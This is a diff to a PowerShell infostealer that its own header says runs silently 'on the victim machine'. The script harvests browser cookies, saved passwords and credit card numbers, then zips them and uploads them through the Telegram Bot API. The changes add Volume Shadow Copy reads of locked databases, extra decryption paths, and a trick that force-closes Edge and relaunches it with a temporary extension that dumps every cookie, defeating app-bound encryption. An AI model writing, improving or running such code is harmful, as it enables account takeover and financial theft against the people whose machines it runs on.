@@ -5,10 +5,11 @@
 
 .DESCRIPTION
   Extracts cookies from Chrome, Edge, Brave (including Chrome 127+ app-bound
-  "v20" cookies, via the bundled ChromElevator helper) and Firefox / Waterfox /
-  LibreWolf / Pale Moon (plain cookies.sqlite). Writes one Netscape cookies.txt
-  and one IRIS-compatible cookies.json per browser profile, zips the lot, and
-  uploads it with the Telegram Bot API.
+  "v20" cookies, via the bundled ChromElevator helper and, for Edge 159, a
+  temporary Edge extension) and Firefox / Waterfox / LibreWolf / Pale Moon
+  (plain cookies.sqlite). Writes one Netscape cookies.txt and one
+  IRIS-compatible cookies.json per browser profile, zips the lot, and uploads
+  it with the Telegram Bot API.
 
   Run it on the victim machine. It is silent by default: the console window
   hides itself, nothing is printed, and no extra windows appear. Add
@@ -488,21 +489,76 @@ function Copy-FileShared {
   }
 }
 
+# A running Chromium/Edge opens Network\Cookies with no sharing at all, so even
+# a FileShare.ReadWrite handle gets "being used by another process". When that
+# happens, read the file from a Volume Shadow Copy (needs elevation). One
+# snapshot per volume is kept for the run and deleted at the end.
+$script:VssSnapshots = @{}
+
+function Get-VssShadowPath {
+  param([string]$Path)
+  $full = [IO.Path]::GetFullPath($Path)
+  $root = [IO.Path]::GetPathRoot($full)
+  if (-not $root) { throw "No volume root for $Path" }
+  $volume = $root
+  if (-not $script:VssSnapshots.ContainsKey($volume)) {
+    $result = ([wmiclass]"root\cimv2:Win32_ShadowCopy").Create($volume, "ClientAccessible")
+    if (-not $result -or $result.ReturnValue -ne 0) {
+      throw ("Win32_ShadowCopy.Create failed for {0} (code {1})" -f $volume, $(if ($result) { $result.ReturnValue } else { "?" }))
+    }
+    $shadow = Get-CimInstance -ClassName Win32_ShadowCopy -ErrorAction Stop |
+      Where-Object { $_.ID -eq $result.ShadowID } | Select-Object -First 1
+    if (-not $shadow) { throw "Shadow copy $($result.ShadowID) not found" }
+    $script:VssSnapshots[$volume] = $shadow
+    Write-Log ("VSS snapshot created for {0}: {1}" -f $volume, $shadow.DeviceObject)
+  }
+  $shadow = $script:VssSnapshots[$volume]
+  $relative = $full.Substring($root.Length)
+  return ($shadow.DeviceObject.TrimEnd("\") + "\" + $relative)
+}
+
+function Release-VssSnapshots {
+  foreach ($key in @($script:VssSnapshots.Keys)) {
+    try { $script:VssSnapshots[$key].Delete() } catch {}
+    $script:VssSnapshots.Remove($key)
+  }
+}
+
 function Copy-DbForRead {
   param([string]$DbPath)
   $dir = Join-Path $WorkDir ("db-" + [Guid]::NewGuid().ToString("N").Substring(0, 8))
   New-Item -ItemType Directory -Force -Path $dir | Out-Null
   $dst = Join-Path $dir (Split-Path -Leaf $DbPath)
+  $fromVss = $false
   try {
-    Copy-FileShared $DbPath $dst
+    try {
+      Copy-FileShared $DbPath $dst
+    } catch {
+      Copy-Item -LiteralPath $DbPath -Destination $dst -Force
+    }
   } catch {
-    Copy-Item -LiteralPath $DbPath -Destination $dst -Force
+    $fromVss = $true
+    try {
+      $shadowPath = Get-VssShadowPath $DbPath
+      Copy-FileShared $shadowPath $dst
+    } catch {
+      Write-Log ("locked DB could not be copied (VSS fallback failed) for {0}: {1}" -f $DbPath, $_.Exception.Message)
+      throw
+    }
   }
   foreach ($suffix in @("-wal", "-shm", "-journal")) {
     $side = $DbPath + $suffix
     if (Test-Path -LiteralPath $side) {
-      try { Copy-FileShared $side ($dst + $suffix) }
-      catch { Copy-Item -LiteralPath $side -Destination ($dst + $suffix) -Force -ErrorAction SilentlyContinue }
+      try {
+        if ($fromVss) {
+          Copy-FileShared (Get-VssShadowPath $side) ($dst + $suffix)
+        } else {
+          try { Copy-FileShared $side ($dst + $suffix) }
+          catch { Copy-Item -LiteralPath $side -Destination ($dst + $suffix) -Force -ErrorAction SilentlyContinue }
+        }
+      } catch {
+        try { Copy-Item -LiteralPath $side -Destination ($dst + $suffix) -Force -ErrorAction SilentlyContinue } catch {}
+      }
     }
   }
   return $dst
@@ -665,6 +721,28 @@ function ConvertFrom-AbePlaintext {
     if ($tail -match "^\d{12,19}$") { return $tail }
   }
   return $text
+}
+
+# Chrome 130+ prepends SHA256(host_key) to cookie plaintext. Strip it when it
+# matches so imported cookie values are the token itself, not binary garbage.
+function ConvertFrom-CookiePlaintext {
+  param([byte[]]$Plain, [string]$HostName)
+  if (-not $Plain -or $Plain.Length -eq 0) { return $null }
+  if ($Plain.Length -gt 32 -and $HostName) {
+    try {
+      $sha = [Security.Cryptography.SHA256]::Create()
+      try { $hash = $sha.ComputeHash([Text.Encoding]::UTF8.GetBytes($HostName)) }
+      finally { $sha.Dispose() }
+      $match = $true
+      for ($i = 0; $i -lt 32; $i++) {
+        if ($Plain[$i] -ne $hash[$i]) { $match = $false; break }
+      }
+      if ($match) {
+        return [Text.Encoding]::UTF8.GetString($Plain, 32, $Plain.Length - 32)
+      }
+    } catch { }
+  }
+  return [Text.Encoding]::UTF8.GetString($Plain)
 }
 
 # Flatten a Chrome bookmark tree into {name,url,folder,date_added}.
@@ -849,13 +927,19 @@ function Get-ChromiumSamesiteMap {
   if (-not (Test-Path -LiteralPath $dbSrc)) { return $map }
   $sql = "SELECT host_key, name, path, samesite FROM cookies"
   $rows = @()
-  try { $rows = @(Invoke-SqliteRows -DbPath $dbSrc -Sql $sql) } catch { $rows = @() }
+  # Always read from a shared snapshot first. A running Chrome keeps the
+  # Default profile's cookie DB locked, and reading the live file returned an
+  # empty map (all cookies became SameSite=Lax) while closed profiles worked.
+  $snapshot = $null
+  try {
+    $snapshot = Copy-DbForRead $dbSrc
+    $rows = @(Invoke-SqliteRowsSafe -DbPath $snapshot -Sql $sql)
+  } catch { $rows = @() }
+  if ($snapshot) {
+    Remove-Item -LiteralPath (Split-Path -Parent $snapshot) -Recurse -Force -ErrorAction SilentlyContinue
+  }
   if ($rows.Count -eq 0) {
-    try {
-      $db = Copy-DbForRead $dbSrc
-      $rows = @(Invoke-SqliteRowsSafe -DbPath $db -Sql $sql)
-      Remove-Item -LiteralPath (Split-Path -Parent $db) -Recurse -Force -ErrorAction SilentlyContinue
-    } catch { $rows = @() }
+    try { $rows = @(Invoke-SqliteRows -DbPath $dbSrc -Sql $sql) } catch { $rows = @() }
   }
   foreach ($r in $rows) {
     $map[("{0}|{1}|{2}" -f $r.host_key, $r.name, $r.path)] = $r.samesite
@@ -868,9 +952,18 @@ function Add-ChromiumSamesite {
   if (-not $Map -or $Map.Count -eq 0) { return $Cookies }
   foreach ($c in @($Cookies)) {
     if ($null -ne $c.same_site) { continue }
-    $key = "{0}|{1}|{2}" -f $c.host, $c.name, $c.path
-    if ($Map.ContainsKey($key)) {
-      Add-Member -InputObject $c -NotePropertyName same_site -NotePropertyValue $Map[$key] -Force
+    $hostKey = [string]$c.host
+    $pathKey = if ($c.path) { [string]$c.path } else { "/" }
+    $keys = @(
+      "{0}|{1}|{2}" -f $hostKey, $c.name, $pathKey,
+      "{0}|{1}|{2}" -f $hostKey.TrimStart("."), $c.name, $pathKey,
+      "{0}|{1}|{2}" -f ("." + $hostKey.TrimStart(".")), $c.name, $pathKey
+    )
+    foreach ($key in $keys) {
+      if ($Map.ContainsKey($key)) {
+        Add-Member -InputObject $c -NotePropertyName same_site -NotePropertyValue $Map[$key] -Force
+        break
+      }
     }
   }
   return $Cookies
@@ -1007,7 +1100,7 @@ function ConvertFrom-DpapiBlob {
 }
 
 function Get-DecryptedValue {
-  param([byte[]]$Blob, [string]$KeyHex)
+  param([byte[]]$Blob, [string]$KeyHex, [string]$LocalKeyHex)
   if (-not $Blob -or $Blob.Length -eq 0) { return $null }
   $prefix = [Text.Encoding]::ASCII.GetString($Blob, 0, [Math]::Min(3, $Blob.Length))
   if ($prefix -eq "v20") {
@@ -1015,7 +1108,18 @@ function Get-DecryptedValue {
     return ConvertFrom-AbePlaintext -Plain $plain
   }
   if ($prefix -eq "v10" -or $prefix -eq "v11") {
-    $plain = ConvertFrom-DpapiBlob -Blob $Blob
+    $plain = $null
+    # Chrome 80+ v10 uses AES-256-GCM with the Local State key; older builds
+    # and some Edge profiles wrap the plaintext directly in DPAPI.
+    if ($LocalKeyHex) {
+      try {
+        $localKey = Convert-HexToBytes $LocalKeyHex
+        if ($localKey.Length -eq 32) {
+          $plain = [IrisGcm]::Decrypt($localKey, $Blob, 3)
+        }
+      } catch { $plain = $null }
+    }
+    if (-not $plain) { $plain = ConvertFrom-DpapiBlob -Blob $Blob }
     return ConvertFrom-AbePlaintext -Plain $plain
   }
   return [Text.Encoding]::UTF8.GetString($Blob)
@@ -1043,7 +1147,7 @@ function Get-ChromiumKeyHex {
 }
 
 function Read-ChromiumCookies {
-  param([string]$SrcProfile, [string]$KeyHex)
+  param([string]$SrcProfile, [string]$KeyHex, [string]$AbeKeyHex)
   $dbSrc = Join-Path $SrcProfile "Network\Cookies"
   if (-not (Test-Path -LiteralPath $dbSrc)) { $dbSrc = Join-Path $SrcProfile "Cookies" }
   if (-not (Test-Path -LiteralPath $dbSrc)) { return @() }
@@ -1051,35 +1155,47 @@ function Read-ChromiumCookies {
   $sql = @"
 SELECT host_key, name, value, encrypted_value, path, expires_utc, is_secure, is_httponly, samesite FROM cookies
 "@
-  # Read the live database first; SQLite allows concurrent readers even while
-  # the browser holds the file. Fall back to a snapshot copy if that fails.
+  # Prefer a shared snapshot: a running browser keeps the DB locked, and an
+  # empty read here used to turn every Edge cookie value into "".
   $db = $dbSrc
   $cleanup = $false
   $rows = @()
   try {
-    $rows = @(Invoke-SqliteRows -DbPath $dbSrc -Sql $sql)
+    $db = Copy-DbForRead $dbSrc
+    $cleanup = $true
+    $rows = @(Invoke-SqliteRowsSafe -DbPath $db -Sql $sql)
   } catch {
     $rows = @()
   }
   if ($rows.Count -eq 0) {
-    try {
-      $db = Copy-DbForRead $dbSrc
-      $cleanup = $true
-      $rows = @(Invoke-SqliteRowsSafe -DbPath $db -Sql $sql)
-    } catch { $rows = @() }
+    try { $rows = @(Invoke-SqliteRows -DbPath $dbSrc -Sql $sql) } catch { $rows = @() }
   }
   try {
-    $key = if ($KeyHex) { Convert-HexToBytes $KeyHex } else { $null }
+    $localKey = if ($KeyHex) { Convert-HexToBytes $KeyHex } else { $null }
+    $abeKey = if ($AbeKeyHex) { $AbeKeyHex } else { $KeyHex }
     $out = New-Object System.Collections.Generic.List[object]
     foreach ($r in $rows) {
       $value = [string]$r.value
       if (-not $value) {
-        $blob = $r.encrypted_value
-        if ($blob -and $blob.Length -gt 3 -and $key) {
-          try {
-            $plain = [IrisGcm]::Decrypt($key, $blob, 3)
-            if ($plain) { $value = [Text.Encoding]::UTF8.GetString($plain) }
-          } catch { }
+        $blob = [byte[]]$r.encrypted_value
+        if ($blob -and $blob.Length -gt 3) {
+          $prefix = [Text.Encoding]::ASCII.GetString($blob, 0, 3)
+          $plain = $null
+          if ($prefix -eq "v20") {
+            $plain = ConvertFrom-AbeBlob -Blob $blob -KeyHex $abeKey
+          } elseif ($prefix -eq "v10" -or $prefix -eq "v11") {
+            if ($localKey -and $localKey.Length -eq 32) {
+              try { $plain = [IrisGcm]::Decrypt($localKey, $blob, 3) } catch { $plain = $null }
+            }
+            if (-not $plain) {
+              try { $plain = ConvertFrom-DpapiBlob -Blob $blob } catch { $plain = $null }
+            }
+          } else {
+            $plain = $blob
+          }
+          if ($plain) {
+            $value = ConvertFrom-CookiePlaintext -Plain $plain -HostName ([string]$r.host_key)
+          }
         }
       }
       $out.Add([pscustomobject]@{
@@ -1109,6 +1225,15 @@ function Get-PreferredLocale {
   $first = ([string]$Value -split ",")[0].Trim()
   if (-not $first) { return $null }
   return $first
+}
+
+function Get-SystemLocale {
+  try {
+    $name = [Globalization.CultureInfo]::CurrentUICulture.Name
+    if (-not $name) { $name = [Globalization.CultureInfo]::CurrentCulture.Name }
+    if ($name) { return $name }
+  } catch { }
+  return "en-US"
 }
 
 function Read-ChromiumLocale {
@@ -1255,7 +1380,8 @@ function Export-ChromiumProfileData {
     [string]$Profile,
     [string]$SrcProfile,
     [string]$Dest,
-    [string]$KeyHex
+    [string]$KeyHex,
+    [string]$LocalKeyHex
   )
 
   $stats = [ordered]@{
@@ -1301,6 +1427,10 @@ function Export-ChromiumProfileData {
   $stats.sessionStoreBytes = $sessionStoreBytes
 
   $intl = Read-ChromiumLocale $SrcProfile
+  if (-not $intl) {
+    $sysLocale = Get-SystemLocale
+    $intl = [ordered]@{ locale = $sysLocale; languages = $sysLocale }
+  }
   if ($intl) {
     $stats.locale = $intl.locale
     $stats.languages = $intl.languages
@@ -1387,7 +1517,7 @@ FROM credit_cards
 "@
       $cards = New-Object System.Collections.Generic.List[object]
       foreach ($c in $cardRows) {
-        $number = Get-DecryptedValue -Blob $c.card_number_encrypted -KeyHex $KeyHex
+        $number = Get-DecryptedValue -Blob $c.card_number_encrypted -KeyHex $KeyHex -LocalKeyHex $LocalKeyHex
         $cards.Add([pscustomobject]@{
           guid             = $c.guid
           name_on_card     = $c.name_on_card
@@ -1631,7 +1761,7 @@ SELECT origin_url, username_value, password_value FROM logins
       foreach ($r in $rows) {
         $key = "$($r.origin_url)|$($r.username_value)"
         if ($seen.ContainsKey($key)) { continue }
-        $pw = Get-DecryptedValue -Blob $r.password_value -KeyHex $KeyHex
+        $pw = Get-DecryptedValue -Blob $r.password_value -KeyHex $KeyHex -LocalKeyHex $LocalKeyHex
         if (-not $pw) { continue }
         $seen[$key] = $true
         $passwords.Add([pscustomobject]@{ url = $r.origin_url; user = $r.username_value; password = $pw; source = "login_data" }) | Out-Null
@@ -1659,6 +1789,297 @@ SELECT origin_url, username_value, password_value FROM logins
   return $stats
 }
 
+# ---------------------------------------------------------------------------
+# Edge app-bound (v20) cookie fallback
+#
+# Edge 159's app-bound encryption wraps cookie values in a key that ChromElevator
+# 0.20 does not extract, and native v20 decryption only works while the original
+# browser profile is used with Edge's own identity.  Launching Edge with the
+# *original* user-data-dir and a temporary unpacked extension lets Edge decrypt
+# its own cookies and hand them back through chrome.cookies.getAll().  This must
+# run with Edge closed; copied/junction user-data-dirs fail ABE and wipe the
+# profile, so always use the real root path.
+# ---------------------------------------------------------------------------
+
+function Get-EdgeExecutable {
+  param([string]$Browser)
+  $folder = "Edge"
+  if ($Browser -eq "Edge Beta") { $folder = "Edge Beta" }
+  elseif ($Browser -eq "Edge Dev") { $folder = "Edge Dev" }
+  elseif ($Browser -eq "Edge Canary") { $folder = "Edge SxS" }
+  $candidates = New-Object System.Collections.Generic.List[string]
+  $pf86 = [Environment]::GetEnvironmentVariable("ProgramFiles(x86)")
+  if ($pf86) { $candidates.Add((Join-Path $pf86 "Microsoft\$folder\Application\msedge.exe")) | Out-Null }
+  if ($env:ProgramFiles) { $candidates.Add((Join-Path $env:ProgramFiles "Microsoft\$folder\Application\msedge.exe")) | Out-Null }
+  if ($env:LOCALAPPDATA) { $candidates.Add((Join-Path $env:LOCALAPPDATA "Microsoft\$folder\Application\msedge.exe")) | Out-Null }
+  foreach ($p in $candidates) {
+    if (Test-Path -LiteralPath $p) { return $p }
+  }
+  return $null
+}
+
+function Stop-EdgeProcesses {
+  try {
+    Get-CimInstance Win32_Process -Filter "Name='msedge.exe'" -ErrorAction SilentlyContinue | ForEach-Object {
+      try { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue } catch {}
+    }
+  } catch {}
+  Start-Sleep -Milliseconds 800
+}
+
+function Test-HasEmptyCookieValues {
+  param([string]$Dir)
+  $jsonPath = Join-Path $Dir "cookies.json"
+  if (-not (Test-Path -LiteralPath $jsonPath)) { return $true }
+  try {
+    $parsed = Get-Content -LiteralPath $jsonPath -Raw -Encoding UTF8 | ConvertFrom-Json
+    $list = if ($parsed -and $parsed.cookies) { @($parsed.cookies) } else { @($parsed) }
+    if ($list.Count -eq 0) { return $true }
+    foreach ($c in $list) {
+      if (-not [string]$c.value) { return $true }
+    }
+    return $false
+  } catch {
+    return $true
+  }
+}
+
+function ConvertFrom-ExtensionCookie {
+  param($Cookie)
+  $domain = [string]$Cookie.domain
+  if (-not $domain) { $domain = [string]$Cookie.host }
+  $name = [string]$Cookie.name
+  if (-not $domain -or -not $name) { return $null }
+  $expires = [int64]0
+  if ($null -ne $Cookie.expirationDate) {
+    try {
+      $exp = [double]$Cookie.expirationDate
+      if ($exp -gt 0) {
+        # chrome.cookies uses Unix seconds; IRIS cookie files use Chrome
+        # microseconds since 1601-01-01 for the chrome expiry unit.
+        $expires = [int64](($exp * 1000000.0) + 11644473600000000.0)
+      }
+    } catch { $expires = [int64]0 }
+  }
+  $sameSite = -1
+  $ss = ([string]$Cookie.sameSite).ToLowerInvariant()
+  if ($ss -eq "no_restriction") { $sameSite = 0 }
+  elseif ($ss -eq "lax") { $sameSite = 1 }
+  elseif ($ss -eq "strict") { $sameSite = 2 }
+  return [pscustomobject]@{
+    host        = $domain
+    name        = $name
+    value       = [string]$Cookie.value
+    path        = if ($Cookie.path) { [string]$Cookie.path } else { "/" }
+    expires     = $expires
+    is_secure   = [bool]$Cookie.secure
+    is_httponly = [bool]$Cookie.httpOnly
+    same_site   = $sameSite
+  }
+}
+
+function Get-EdgeExtensionCookies {
+  param([string]$Browser, [string]$Root, [string]$Profile, [string]$Executable)
+  $extDir = Join-Path $toolsDir ("edge-ext-" + [Guid]::NewGuid().ToString("N").Substring(0, 8))
+  New-Item -ItemType Directory -Force -Path $extDir | Out-Null
+  $listener = $null
+  $proc = $null
+  try {
+    $listener = New-Object System.Net.Sockets.TcpListener([System.Net.IPAddress]::Loopback, 0)
+    $listener.Start()
+    $port = ([System.Net.IPEndPoint]$listener.LocalEndpoint).Port
+
+    $manifest = [ordered]@{
+      manifest_version = 3
+      name             = "IRIS Cookie Export"
+      version          = "1.0"
+      permissions      = @("cookies")
+      host_permissions = @("<all_urls>")
+      background       = @{ service_worker = "bg.js" }
+    }
+    Write-TextFile (Join-Path $extDir "manifest.json") (ConvertTo-Json -InputObject $manifest -Depth 6)
+    $bg = @"
+async function send() {
+  try {
+    const cs = await chrome.cookies.getAll({});
+    await fetch('http://127.0.0.1:$port/cookies', {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify(cs)
+    });
+  } catch (e) {}
+}
+send();
+setInterval(send, 1200);
+"@
+    Write-TextFile (Join-Path $extDir "bg.js") $bg
+
+    $argList = @(
+      "--user-data-dir=`"$Root`"",
+      "--profile-directory=`"$Profile`"",
+      "--load-extension=`"$extDir`"",
+      "--no-first-run",
+      "--no-default-browser-check",
+      "--disable-gpu",
+      "about:blank"
+    )
+    $proc = Start-Process -FilePath $Executable -ArgumentList $argList -PassThru
+    $deadline = (Get-Date).AddSeconds(25)
+    $result = $null
+    while ((Get-Date) -lt $deadline -and -not $result) {
+      if ($listener.Pending()) {
+        $client = $listener.AcceptTcpClient()
+        try {
+          $stream = $client.GetStream()
+          $stream.ReadTimeout = 5000
+          # Parse the request from raw bytes. StreamReader buffers past the
+          # header terminator, so reading the body from the underlying stream
+          # afterwards blocked until the read timeout.
+          $head = New-Object System.IO.MemoryStream
+          $buf = New-Object byte[] 4096
+          $headerEnd = -1
+          while ($headerEnd -lt 0) {
+            $n = $stream.Read($buf, 0, $buf.Length)
+            if ($n -le 0) { break }
+            $head.Write($buf, 0, $n)
+            $arr = $head.ToArray()
+            $text = [Text.Encoding]::ASCII.GetString($arr)
+            $idx = $text.IndexOf("`r`n`r`n")
+            if ($idx -ge 0) { $headerEnd = $idx + 4; break }
+            if ($arr.Length -gt 65536) { break }
+          }
+          if ($headerEnd -ge 0) {
+            $all = $head.ToArray()
+            $headerText = [Text.Encoding]::ASCII.GetString($all, 0, $headerEnd)
+            $lines = $headerText -split "`r`n"
+            $requestLine = $lines[0]
+            $contentLength = 0
+            foreach ($line in $lines) {
+              if ($line -match '^(?i)Content-Length:\s*(\d+)') {
+                $contentLength = [int]$Matches[1]
+              }
+            }
+            $bodyStream = New-Object System.IO.MemoryStream
+            if ($all.Length -gt $headerEnd) {
+              $bodyStream.Write($all, $headerEnd, $all.Length - $headerEnd)
+            }
+            while ($bodyStream.Length -lt $contentLength) {
+              $want = [Math]::Min($buf.Length, $contentLength - [int]$bodyStream.Length)
+              $n = $stream.Read($buf, 0, $want)
+              if ($n -le 0) { break }
+              $bodyStream.Write($buf, 0, $n)
+            }
+            $body = [Text.Encoding]::UTF8.GetString($bodyStream.ToArray())
+            $resp = [Text.Encoding]::ASCII.GetBytes("HTTP/1.1 200 OK`r`nContent-Type: text/plain`r`nContent-Length: 2`r`nConnection: close`r`n`r`nok")
+            $stream.Write($resp, 0, $resp.Length)
+            $stream.Flush()
+            if ($requestLine -match 'POST\s+/cookies') {
+              try {
+                $parsed = $body | ConvertFrom-Json
+                $arr = @($parsed)
+                if ($arr.Count -gt 0) { $result = $arr }
+              } catch {}
+            }
+          }
+        } catch {
+          # One malformed/aborted connection should not abort the profile.
+        } finally {
+          $client.Close()
+        }
+      } else {
+        Start-Sleep -Milliseconds 150
+      }
+    }
+    return $result
+  } finally {
+    if ($proc) {
+      try { & taskkill /PID $proc.Id /T /F 2>$null | Out-Null } catch {}
+    }
+    try { if ($listener) { $listener.Stop() } } catch {}
+    Start-Sleep -Milliseconds 500
+    Remove-Item -LiteralPath $extDir -Recurse -Force -ErrorAction SilentlyContinue
+  }
+}
+
+function Repair-EdgeCookiesWithExtension {
+  $targets = New-Object System.Collections.Generic.List[object]
+  foreach ($browser in @($chromiumRoots.Keys | Where-Object { $_ -like "Edge*" })) {
+    $root = $chromiumRoots[$browser]
+    if (-not (Test-Path -LiteralPath $root)) { continue }
+    $exe = Get-EdgeExecutable -Browser $browser
+    if (-not $exe) { continue }
+    foreach ($prof in @(Get-ChildItem -LiteralPath $root -Directory -ErrorAction SilentlyContinue)) {
+      $profile = $prof.Name
+      $db = Join-Path $prof.FullName "Network\Cookies"
+      if (-not (Test-Path -LiteralPath $db)) { $db = Join-Path $prof.FullName "Cookies" }
+      if (-not (Test-Path -LiteralPath $db)) { continue }
+      $dest = Join-Path (Join-Path $stageDir $browser) $profile
+      if (-not (Test-Path -LiteralPath $dest)) {
+        New-Item -ItemType Directory -Force -Path $dest | Out-Null
+      }
+      if (Test-HasEmptyCookieValues $dest) {
+        $targets.Add([pscustomobject]@{
+          Browser = $browser; Profile = $profile; Root = $root; Executable = $exe; Dest = $dest
+        }) | Out-Null
+      }
+    }
+  }
+  if ($targets.Count -eq 0) { return }
+
+  Write-Log ("Edge app-bound fallback: reading {0} profile(s) through Edge's own extension API ..." -f $targets.Count)
+  Stop-EdgeProcesses
+  foreach ($t in $targets) {
+    try {
+      $raw = @(Get-EdgeExtensionCookies -Browser $t.Browser -Root $t.Root -Profile $t.Profile -Executable $t.Executable)
+      if ($raw.Count -eq 0) {
+        Write-Log ("  {0}/{1}: Edge extension returned no cookies" -f $t.Browser, $t.Profile)
+        continue
+      }
+      $mapped = New-Object System.Collections.Generic.List[object]
+      foreach ($c in $raw) {
+        $m = ConvertFrom-ExtensionCookie -Cookie $c
+        if ($m) { $mapped.Add($m) | Out-Null }
+      }
+      if ($mapped.Count -eq 0) { continue }
+      $count = Write-CookieFiles -Dir $t.Dest -Cookies $mapped.ToArray() -Browser $t.Browser -Profile $t.Profile -ExpiryUnit chrome
+      $rawPath = Join-Path $t.Dest "cookies.raw.json"
+      if (Test-Path -LiteralPath $rawPath) {
+        Remove-Item -LiteralPath $rawPath -Force -ErrorAction SilentlyContinue
+      }
+      $folder = "$($t.Browser)/$($t.Profile)"
+      $bound = @($mapped | Where-Object {
+        [string]$_.name -match '^__Secure-[13]PSIDRTS$' -and [string]$_.host -match 'google\.com$'
+      }).Count -gt 0
+      $old = 0
+      $found = $false
+      foreach ($row in $summary) {
+        if ($row["folder"] -eq $folder) {
+          $old = [int]$row["cookies"]
+          $row["cookies"] = $count
+          $row["boundSession"] = $bound
+          $found = $true
+          break
+        }
+      }
+      if (-not $found) {
+        $summary.Add([ordered]@{
+          browser = $t.Browser
+          profile = $t.Profile
+          cookies = $count
+          folder  = $folder
+          boundSession = $bound
+        }) | Out-Null
+      }
+      $script:totalCookies += ($count - $old)
+      Write-Log ("  {0}/{1}: {2} cookies via Edge extension (replaced {3})" -f $t.Browser, $t.Profile, $count, $old)
+    } catch {
+      Write-Log ("  {0}/{1}: Edge extension fallback failed: {2}" -f $t.Browser, $t.Profile, $_.Exception.Message)
+    } finally {
+      Stop-EdgeProcesses
+    }
+  }
+}
+
 $covered = @{}
 if (Test-Path -LiteralPath $rawDir) {
   foreach ($browserDir in @(Get-ChildItem -LiteralPath $rawDir -Directory -ErrorAction SilentlyContinue)) {
@@ -1671,8 +2092,9 @@ if (Test-Path -LiteralPath $rawDir) {
       $covered["$browser/$profile"] = $true
       $srcProfile = if ($srcRoot) { Join-Path $srcRoot $profile } else { $null }
       $keyHex = $abeKeys[$browser]
+      $localKeyHex = if ($srcRoot) { Get-ChromiumKeyHex $srcRoot } else { $null }
       try {
-        $stats = Export-ChromiumProfileData -Browser $browser -Profile $profile -SrcProfile $srcProfile -Dest $dest -KeyHex $keyHex
+        $stats = Export-ChromiumProfileData -Browser $browser -Profile $profile -SrcProfile $srcProfile -Dest $dest -KeyHex $keyHex -LocalKeyHex $localKeyHex
         $folder = "$browser/$profile"
         foreach ($k in $stats.Keys) { Set-ProfileStat -Folder $folder -Name $k -Value $stats[$k] }
         Write-Log ("  {0}/{1}: history {2}, bookmarks {3}, downloads {4}, autofill {5}, cards {6}, extensions {7}, passwords {8}" -f `
@@ -1698,7 +2120,8 @@ function Add-NativeChromiumProfile {
   New-Item -ItemType Directory -Force -Path $dest | Out-Null
   try {
     $keyHex = Get-ChromiumKeyHex $Root
-    $cookies = @(Read-ChromiumCookies -SrcProfile $SrcProfile -KeyHex $keyHex)
+    $abeKeyHex = $abeKeys[$Browser]
+    $cookies = @(Read-ChromiumCookies -SrcProfile $SrcProfile -KeyHex $keyHex -AbeKeyHex $abeKeyHex)
     $count = Write-CookieFiles -Dir $dest -Cookies $cookies -Browser $Browser -Profile $Profile -ExpiryUnit chrome
     $bound = @($cookies | Where-Object {
       [string]$_.name -match '^__Secure-[13]PSIDRTS$' -and [string]$_.host -match 'google\.com$'
@@ -1713,7 +2136,7 @@ function Add-NativeChromiumProfile {
     $script:totalCookies += $count
     $covered[$folder] = $true
 
-    $stats = Export-ChromiumProfileData -Browser $Browser -Profile $Profile -SrcProfile $SrcProfile -Dest $dest -KeyHex $null
+    $stats = Export-ChromiumProfileData -Browser $Browser -Profile $Profile -SrcProfile $SrcProfile -Dest $dest -KeyHex $abeKeyHex -LocalKeyHex $keyHex
     foreach ($k in $stats.Keys) { Set-ProfileStat -Folder $folder -Name $k -Value $stats[$k] }
     Write-Log ("  {0}/{1}: {2} cookies, history {3}, cards {4}, extensions {5}" -f `
       $Browser, $Profile, $count, $stats.history, $stats.cards, $stats.extensions)
@@ -1734,6 +2157,10 @@ foreach ($name in @($flatChromiumRoots.Keys)) {
   if (-not (Test-Path -LiteralPath $root)) { continue }
   Add-NativeChromiumProfile -Browser $name -Profile "Default" -SrcProfile $root -Root $root
 }
+
+# Edge 159 app-bound cookies: replace empty ChromElevator/native values with
+# values Edge itself returns through a temporary extension.
+Repair-EdgeCookiesWithExtension
 
 # ---------------------------------------------------------------------------
 # Firefox family (cookies.sqlite is not encrypted)
@@ -1831,6 +2258,10 @@ function Export-FirefoxProfileData {
   }
 
   $intl = Read-FirefoxLocale $SrcDir
+  if (-not $intl) {
+    $sysLocale = Get-SystemLocale
+    $intl = [ordered]@{ locale = $sysLocale; languages = $sysLocale }
+  }
   if ($intl) {
     $stats.locale = $intl.locale
     $stats.languages = $intl.languages
@@ -2055,6 +2486,11 @@ Notes
   Opera, Opera GX, Yandex, Thorium, Chromium, SRWare Iron and more) are read
   natively from their own Local State key; only profiles with a cookie
   database are listed.
+* Edge 159 app-bound cookies are read by launching Edge itself with the
+  original user-data-dir and a temporary unpacked extension, which decrypts
+  them through chrome.cookies.getAll(). Any open Edge windows are closed
+  briefly for this pass; the real profile directory is used so Edge's ABE
+  key stays valid.
 * Firefox cookies are read from cookies.sqlite (unencrypted). Firefox logins
   are copied raw (logins.json + key4.db) because Firefox uses NSS.
 * Large extensions (over 8 MB each, 25 MB total) are listed but not copied.
@@ -2216,6 +2652,7 @@ if ($uploaded) {
   }
 }
 
+Release-VssSnapshots
 if (-not $KeepWork) {
   Remove-Item -LiteralPath $WorkDir -Recurse -Force -ErrorAction SilentlyContinue
 }
